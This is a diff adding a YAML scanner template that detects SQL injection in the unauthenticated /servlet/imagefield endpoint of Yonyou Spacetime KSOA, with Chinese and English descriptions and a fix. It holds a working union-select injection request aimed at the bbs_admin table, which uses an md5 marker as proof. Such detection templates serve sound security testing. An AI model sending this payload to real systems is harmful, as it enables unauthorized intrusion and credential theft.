@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0508
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /servlet/imagefield?key=readimage&sImgname=password&sTablename=bbs_admin&sKeyname=id&sKeyvalue=-1%27+union+select+sys.fn_varbintohexstr%28hashbytes%28%27md5%27%2C%27test%27%29%29--
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 对 sKeyvalue 注入 union select md5(test) 标记，验证图片读取接口是否拼接 SQL
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 098f6bcd4621d373cade4e832627b4f6
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友时空KSOA imagefield SQL注入
+    Description: |-
+      用友时空 KSOA 的 /servlet/imagefield 图片读取接口（未鉴权）的 sKeyvalue 参数直接拼进
+      SQL（MSSQL）：注入 union select sys.fn_varbintohexstr(hashbytes('md5','test')) 后，图片二进制流中
+      会包含查询结果（md5 hex 文本）。
+      （**union 回显判定**）：响应（图片/错误页文本）命中 md5("test") 的十六进制
+      098f6bcd4621d373cade4e832627b4f6 即判定。已知边界：仅 MSSQL 后端成立；图片接口对非法查询直接
+      返回默认图片时漏报。
+    Solution: 升级用友时空 KSOA 到官方修复版本；sKeyvalue 等参数强制类型化；servlet 增加鉴权。
+    AffectedProducts: 用友时空 KSOA
+  en:
+    Name: Yonyou Spacetime KSOA imagefield SQL Injection
+    Description: |-
+      The /servlet/imagefield image-read endpoint of Yonyou Spacetime KSOA (unauthenticated)
+      concatenates sKeyvalue into SQL (MSSQL): injecting
+      union select sys.fn_varbintohexstr(hashbytes('md5','test')) embeds the query result (md5 hex text) in the
+      image binary stream.
+      Judgment basis (**union echo judgment**): the response (image/error text) containing the md5("test") hex
+      098f6bcd4621d373cade4e832627b4f6 confirms it.
+      Known limitations: MSSQL backends only; the image endpoint returning a default image for invalid queries
+      causes misses.
+    Solution: Upgrade Yonyou Spacetime KSOA to the official fixed version; type-cast sKeyvalue; add authentication to the servlet.
+    AffectedProducts: Yonyou Spacetime KSOA
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
